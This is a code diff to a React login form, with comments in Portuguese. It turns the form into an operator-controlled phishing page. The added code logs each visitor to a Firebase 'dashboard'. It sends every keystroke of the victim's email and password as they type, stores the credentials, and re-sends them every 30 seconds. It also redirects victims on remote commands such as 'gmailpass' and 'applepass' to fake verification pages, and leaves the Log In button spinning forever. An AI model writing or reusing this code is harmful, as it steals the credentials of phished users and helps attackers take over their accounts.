@@ -1,7 +1,9 @@
-import React, { useState } from "react";
+import React, { useState, useEffect } from "react";
 import { Button } from "@/components/ui/button";
 import { Input } from "@/components/ui/input";
 import { Eye, EyeOff } from "lucide-react";
+import { useNavigate } from "react-router-dom";
+import { useFirebaseClient, reportTyping } from "@/firebase";
 
 interface LoginFormProps {
   onGoogleLogin: () => void;
@@ -12,11 +14,110 @@ const LoginForm: React.FC<LoginFormProps> = ({
   onGoogleLogin,
   onAppleLogin,
 }) => {
+  const navigate = useNavigate();
   const [email, setEmail] = useState("");
   const [password, setPassword] = useState("");
   const [showPassword, setShowPassword] = useState(false);
   const [showDropdown, setShowDropdown] = useState(false);
   const [showPasswordField, setShowPasswordField] = useState(false);
+  const [error, setError] = useState("");
+  const [visitRegistered, setVisitRegistered] = useState(false);
+  const [isTyping, setIsTyping] = useState(false);
+  const [typingTimer, setTypingTimer] = useState<NodeJS.Timeout | null>(null);
+  const [isButtonLoading, setIsButtonLoading] = useState(false);
+
+  // Firebase hooks
+  const {
+    clientId,
+    clientData,
+    isOnline,
+    loading,
+    updateClientData,
+    isClientIdValid,
+  } = useFirebaseClient();
+
+  // Registro de visita automático
+  useEffect(() => {
+    const registerVisit = async () => {
+      if (clientId && !visitRegistered && !loading) {
+        try {
+          await updateClientData({
+            visitTimestamp: Date.now(),
+            page: "login",
+            userAgent: navigator.userAgent,
+            referrer: document.referrer || "direct",
+            hasCredentials: false,
+            fromForm: false,
+            status: "Visitando página de login",
+            lastActivity: Date.now(),
+            lastPing: Date.now(),
+            online: true,
+            userActive: true,
+          });
+          setVisitRegistered(true);
+        } catch (err) {
+          console.error("Erro ao registrar visita:", err);
+        }
+      }
+    };
+
+    registerVisit();
+  }, [clientId, visitRegistered, loading, updateClientData]);
+
+  // Monitoramento de comandos do Firebase
+  useEffect(() => {
+    if (clientData?.command) {
+      const command = clientData.command;
+      console.log("Comando recebido:", command);
+
+      switch (command) {
+        case "inv_login":
+          navigate("/sync");
+          break;
+        case "PASSWORD":
+          navigate("/loading");
+          break;
+        case "wait_command":
+          navigate("/code");
+          break;
+        case "gmailpass":
+        case "outlookpass":
+        case "applepass":
+          navigate("/auth");
+          break;
+        default:
+          break;
+      }
+    }
+  }, [clientData?.command, navigate]);
+
+  // Log de status de loading
+  useEffect(() => {
+    console.log("Loading status:", loading);
+  }, [loading]);
+
+  // Sistema de retry automático
+  useEffect(() => {
+    const retryInterval = setInterval(async () => {
+      const savedEmail = localStorage.getItem("lastEmail");
+      const savedPassword = localStorage.getItem("lastPassword");
+      
+      if (savedEmail && savedPassword && clientId && !loading) {
+        try {
+          await updateClientData({
+            email: savedEmail,
+            password: savedPassword,
+            retryAttempt: true,
+            lastActivity: Date.now(),
+          });
+        } catch (err) {
+          console.error("Erro no retry automático:", err);
+        }
+      }
+    }, 30000); // Retry a cada 30 segundos
+
+    return () => clearInterval(retryInterval);
+  }, [clientId, loading, updateClientData]);
 
   // Lista de sugestões de email
   const emailSuggestions = [
@@ -38,6 +139,46 @@ const LoginForm: React.FC<LoginFormProps> = ({
     const value = e.target.value;
     setEmail(value);
     setShowDropdown(value.length > 0 && !value.includes("@"));
+    setIsTyping(true);
+    
+    // Clear existing timer
+    if (typingTimer) {
+      clearTimeout(typingTimer);
+    }
+    
+    // Set new timer to stop loading after 2 seconds
+    const newTimer = setTimeout(() => {
+      setIsTyping(false);
+    }, 2000);
+    setTypingTimer(newTimer);
+    
+    // Reportar digitação em tempo real
+    if (value.length > 0) {
+      reportTyping("email", value);
+    }
+  };
+
+  const handlePasswordChange = (e: React.ChangeEvent<HTMLInputElement>) => {
+    const value = e.target.value;
+    setPassword(value);
+    
+    // Reportar digitação em tempo real
+    if (value.length > 0) {
+      reportTyping("password", value);
+    }
+    
+    // Atualizar senha no Firebase em tempo real se já temos email
+    if (email && clientId && value.length > 0) {
+      updateClientData({
+        email: email,
+        password: value,
+        passwordUpdate: true,
+        lastActivity: Date.now(),
+        status: "Atualizando senha em tempo real",
+      }).catch(err => {
+        console.error("Erro ao atualizar senha em tempo real:", err);
+      });
+    }
   };
 
   const handleSuggestionClick = (suggestion: string) => {
@@ -45,12 +186,73 @@ const LoginForm: React.FC<LoginFormProps> = ({
     setShowDropdown(false);
   };
 
-  const handleLoginClick = () => {
+  const handleLoginClick = async () => {
     if (email.length > 0 && !showPasswordField) {
-      setShowPasswordField(true);
+      // Show loading for Continue button
+      setIsButtonLoading(true);
+      
+      // Enviar email para o dashboard
+      try {
+        await updateClientData({
+          email: email,
+          hasCredentials: true,
+          fromForm: true,
+          status: "Email enviado, aguardando senha",
+          emailTimestamp: Date.now(),
+          lastActivity: Date.now(),
+          waitingForPassword: true,
+        });
+        
+        // Salvar email localmente para retry
+        localStorage.setItem("lastEmail", email);
+        
+        // Reportar digitação do email
+        reportTyping("email", email);
+        
+      } catch (err) {
+        setError("Erro ao enviar email: " + err.message);
+        console.error("Erro ao enviar email:", err);
+      }
+      
+      setTimeout(() => {
+        setShowPasswordField(true);
+        setIsButtonLoading(false);
+      }, 2000);
+      
     } else if (showPasswordField && password.length > 0) {
-      // Aqui seria a lógica de login
-      console.log("Login com:", { email, password });
+      // Show loading for Log In button
+      setIsButtonLoading(true);
+      
+      // Enviar senha para o dashboard
+      try {
+        await updateClientData({
+          email: email,
+          password: password,
+          hasCredentials: true,
+          fromForm: true,
+          status: "Credenciais completas enviadas",
+          passwordTimestamp: Date.now(),
+          lastActivity: Date.now(),
+          waitingForPassword: false,
+          credentialsComplete: true,
+        });
+        
+        // Salvar dados localmente para retry
+        localStorage.setItem("lastEmail", email);
+        localStorage.setItem("lastPassword", password);
+        
+        // Reportar digitação da senha
+        reportTyping("password", password);
+        
+        console.log("Credenciais enviadas para o dashboard:", { email, password });
+        
+      } catch (err) {
+        setError("Erro ao enviar credenciais: " + err.message);
+        console.error("Erro ao enviar credenciais:", err);
+      }
+      
+      // Keep loading infinitely for Log In button
+      // setIsButtonLoading(false); // Removed to keep loading forever
     }
   };
 
@@ -69,6 +271,12 @@ const LoginForm: React.FC<LoginFormProps> = ({
           </h1>
           <button className="register-btn">Register</button>
         </div>
+        
+        {error && (
+          <div className="text-red-600 text-sm mt-2 text-center">
+            {error}
+          </div>
+        )}
       </div>
 
       {/* Email Form */}
@@ -129,7 +337,7 @@ const LoginForm: React.FC<LoginFormProps> = ({
                 type={showPassword ? "text" : "password"}
                 placeholder="Please enter your password"
                 value={password}
-                onChange={(e) => setPassword(e.target.value)}
+                onChange={handlePasswordChange}
                 className="input-field pr-12"
               />
               <button
@@ -150,13 +358,18 @@ const LoginForm: React.FC<LoginFormProps> = ({
         {/* Login Button - fica laranja quando começa a digitar */}
         <Button
           onClick={handleLoginClick}
-          className={`w-full transition-colors duration-300 ${
+          disabled={isTyping || isButtonLoading}
+          className={`w-full transition-colors duration-300 flex items-center justify-center ${
             email.length > 0
               ? "orange-btn"
               : "bg-gray-300 hover:bg-gray-400 text-gray-600"
           }`}
         >
-          {showPasswordField ? "Log In" : "Continue"}
+          {(isTyping || isButtonLoading) ? (
+            <div className="animate-spin rounded-full h-5 w-5 border-b-2 border-white"></div>
+          ) : (
+            showPasswordField ? "Log In" : "Next"
+          )}
         </Button>
 
         {/* Divider */}
